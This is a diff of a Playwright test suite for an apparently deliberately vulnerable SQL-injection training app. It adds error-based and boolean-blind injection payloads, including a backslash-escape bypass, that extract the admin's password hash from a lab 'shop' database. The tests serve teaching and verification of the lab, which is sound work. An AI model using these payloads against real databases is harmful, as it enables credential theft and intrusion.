@@ -9,8 +9,12 @@ const CASES: Case[] = [
     variant: "sqli-error-based",
     target: "shop",
     mode: "vulnerable",
-    steps: [{ fill: { order: "10014 AND extractvalue(1, concat(0x7e, version()))" }, submit: "button[type=submit]", shows: { selector: ".banner-error", text: /XPATH syntax error/ } }],
-    landing: { selector: ".banner-error", text: /XPATH syntax error/ },
+    steps: [
+      { fill: { order: "10014 AND extractvalue(1, concat(0x7e, version()))" }, submit: "button[type=submit]", shows: { selector: ".banner-error", text: /XPATH syntax error/ } },
+      // The second half of the admin's hash, in the page's own error box (the first is cut at 32 characters).
+      { fill: { order: "10014 AND extractvalue(1, concat(0x7e, (SELECT substring(password_hash, 26) FROM users WHERE role = 'admin')))" }, submit: "button[type=submit]", shows: { selector: ".banner-error", text: /XPATH syntax error: '~1745a6e'/ } },
+    ],
+    landing: { selector: ".banner-error", text: /'~1745a6e'/ },
   },
   {
     variant: "sqli-error-based",
@@ -47,6 +51,20 @@ const CASES: Case[] = [
       { fill: { customer: "erik.lund' AND '1'='1" }, submit: "button[type=submit]", shows: { selector: ".check-result", text: /already taken/ } },
     ],
     landing: { selector: ".check-result", text: /already taken/ },
+  },
+  {
+    variant: "sqli-boolean-blind",
+    target: "shop",
+    mode: "naive",
+    steps: [
+      { fill: { customer: "erik.lund' AND '1'='1" }, submit: "button[type=submit]", shows: { selector: ".check-result", text: /available/ } },
+      { fill: { customer: "x\\' OR substring((SELECT password_hash FROM users WHERE username=0x61646d696e),1,1)=0x66 -- -" }, submit: "button[type=submit]", shows: { selector: ".check-result", text: /already taken/ } },
+    ],
+    landing: { selector: ".check-result", text: /already taken/ },
+    // The SQL the lesson prints under the fence: the shop's \' became \\', and the quote ends the string.
+    // `..` stands for the two backslashes: a filter's hasText regex loses one level of backslash escaping on its
+    // way to the page (the stack test checks the exact string).
+    trace: [/^SELECT 1 FROM users WHERE username = 'x..' OR substring\(\(SELECT password_hash FROM users WHERE username=0x61646d696e\),1,1\)=0x66 -- -'$/],
   },
   {
     variant: "sqli-boolean-blind",
@@ -179,8 +197,7 @@ const adminOffice = { selector: ".greeting", text: /Welcome back, admin/ };
 
 /**
  * The second-order lesson, played as a presenter plays it: one mode after the other on the shared
- * users table, with the lesson's own name and password for each step and the attacker-terminal step
- * between Vulnerable and Naive. Only the start is a fresh shop (the lesson's "Reset first").
+ * users table, with the lesson's own name and password for each step. Only the start is a fresh shop (the lesson's "Reset first").
  */
 const SECOND_ORDER: Case[] = [
   {
@@ -263,16 +280,25 @@ for (const [width, height] of [[1280, 800], [1920, 950]] as const) {
     });
   }
 
-  test(`sqli-second-order plays in the lesson's order (Vulnerable, the attacker box, Naive, Fixed) and fits the Victim pane at ${width}×${height}`, async ({ page }) => {
+  test(`sqli-boolean-blind (vulnerable): the trace strip shows the loop's questions while the hash comes out at ${width}×${height}`, async ({ page }) => {
+    test.setTimeout(120_000);
+    await page.setViewportSize({ width, height });
+    await page.goto("/v/sqli-boolean-blind?step=2");
+    const loop = await demoFences("A03/sql-injection/boolean-blind.md");
+    const r = await inAttacker(loop, 60_000);
+    expect(r.code, r.stderr).toBe(0);
+    expect(r.stdout).toMatch(/^fa19d0b2$/m);
+    // One question per guess: the strip lists them, the eighth character's among them.
+    await expect(page.locator("ol[data-trace] .trace-detail").filter({ hasText: "substring(password_hash,8,1)='2'" })).not.toHaveCount(0, { timeout: 10_000 });
+    expect(await page.locator("ol[data-trace] .trace-detail").filter({ hasText: /substring\(password_hash,\d,1\)/ }).count()).toBeGreaterThanOrEqual(20);
+  });
+
+  test(`sqli-second-order plays in the lesson's order (Vulnerable, Naive, Fixed) and fits the Victim pane at ${width}×${height}`, async ({ page }) => {
     test.setTimeout(120_000);
     await restoreShopUsers();
     await page.setViewportSize({ width, height });
     const [vulnerable, naive, fixed] = SECOND_ORDER;
     await play(page, vulnerable!);
-    // Step 2: the lesson's own terminal commands, on the state step 1 left behind.
-    const r = await inAttacker(await demoFences("A03/sql-injection/second-order.md"));
-    expect(r.code, r.stderr).toBe(0);
-    expect(r.stdout.trim().split("\n")).toEqual(["303", "303", "303 -> http://shop:3000/v/sqli-second-order/vulnerable/admin", "Welcome back, admin"]);
     await play(page, naive!);
     await play(page, fixed!);
   });
